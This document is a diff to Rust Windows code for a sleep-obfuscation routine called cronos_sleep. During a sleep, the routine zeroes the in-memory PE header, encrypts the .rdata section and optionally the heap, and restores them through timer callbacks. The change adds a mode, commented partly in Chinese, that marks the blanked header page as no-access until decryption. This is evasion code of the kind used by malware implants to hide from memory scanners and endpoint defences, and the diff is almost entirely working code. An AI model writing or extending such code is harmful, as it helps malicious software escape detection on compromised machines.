@@ -21,7 +21,8 @@ use windows_sys::Win32::System::Diagnostics::ToolHelp::{
 use windows_sys::Win32::System::LibraryLoader::GetModuleHandleW;
 use windows_sys::Win32::System::Memory::{
     GetProcessHeap, HeapLock, HeapUnlock, HeapWalk, MEMORY_BASIC_INFORMATION,
-    PAGE_EXECUTE_READWRITE, PAGE_READWRITE, PROCESS_HEAP_ENTRY, VirtualProtect, VirtualQuery,
+    PAGE_EXECUTE_READWRITE, PAGE_NOACCESS, PAGE_READWRITE, PROCESS_HEAP_ENTRY, VirtualProtect,
+    VirtualQuery,
 };
 use windows_sys::Win32::System::SystemServices::{IMAGE_DOS_HEADER, PROCESS_HEAP_ENTRY_BUSY};
 use windows_sys::Win32::System::Threading::{
@@ -112,6 +113,8 @@ struct ObfContext {
     header_backup_len: usize,
     /// Protection flags saved by the encrypt callback; 0 = not yet saved.
     old_header_protect: AtomicU32,
+    /// hardened 模式：PE 头清零后把首页改成不可访问，解密前再改回可写。
+    header_noaccess: bool,
     /// Pointer to the in-memory `.rdata` section, or null if not found.
     rdata_ptr: *mut u8,
     /// Size in bytes of the `.rdata` section, or 0 if not found.
@@ -171,6 +174,15 @@ unsafe extern "system" fn encrypt_callback(param: *mut c_void, _fired_due_to_tim
         // cronos_sleep() before the timers were started.
         let header_slice = std::slice::from_raw_parts_mut(ctx.base_ptr, ctx.header_backup_len);
         header_slice.fill(0);
+        if ctx.header_noaccess {
+            let mut dummy: u32 = 0;
+            VirtualProtect(
+                ctx.base_ptr as *const c_void,
+                ctx.header_backup_len,
+                PAGE_NOACCESS,
+                &mut dummy,
+            );
+        }
     }
 
     // ── .rdata section ────────────────────────────────────────────────
@@ -253,6 +265,16 @@ unsafe extern "system" fn decrypt_callback(param: *mut c_void, _fired_due_to_tim
     // ── PE header region ──────────────────────────────────────────────
     let old_header = ctx.old_header_protect.load(Ordering::Relaxed);
     if old_header != 0 {
+        if ctx.header_noaccess {
+            // 加密回调把首页锁成 NOACCESS，写入备份前先改回可写。
+            let mut dummy: u32 = 0;
+            VirtualProtect(
+                ctx.base_ptr as *const c_void,
+                ctx.header_backup_len,
+                PAGE_READWRITE,
+                &mut dummy,
+            );
+        }
         // Restore header bytes from the backup.
         let header_slice = std::slice::from_raw_parts_mut(ctx.base_ptr, ctx.header_backup_len);
         header_slice.copy_from_slice(&ctx.header_backup[..ctx.header_backup_len]);
@@ -423,7 +445,11 @@ unsafe fn process_thread_count() -> u32 {
 ///
 /// Returns a [`CronosError`] if any Windows API call fails.  The caller
 /// should fall back to a plain sleep on error.
-pub fn cronos_sleep(duration_ms: u64, heap_enc: bool) -> Result<(), CronosError> {
+pub fn cronos_sleep(
+    duration_ms: u64,
+    heap_enc: bool,
+    harden_headers: bool,
+) -> Result<(), CronosError> {
     // SAFETY: All Win32 calls follow their documented API contracts.
     // Pointer validity is maintained through the struct's lifetime, which
     // outlives both timer callbacks (enforced by DeleteTimerQueueEx with
@@ -513,6 +539,7 @@ pub fn cronos_sleep(duration_ms: u64, heap_enc: bool) -> Result<(), CronosError>
             header_backup,
             header_backup_len,
             old_header_protect: AtomicU32::new(0),
+            header_noaccess: harden_headers,
             rdata_ptr,
             rdata_size,
             old_rdata_protect: AtomicU32::new(0),
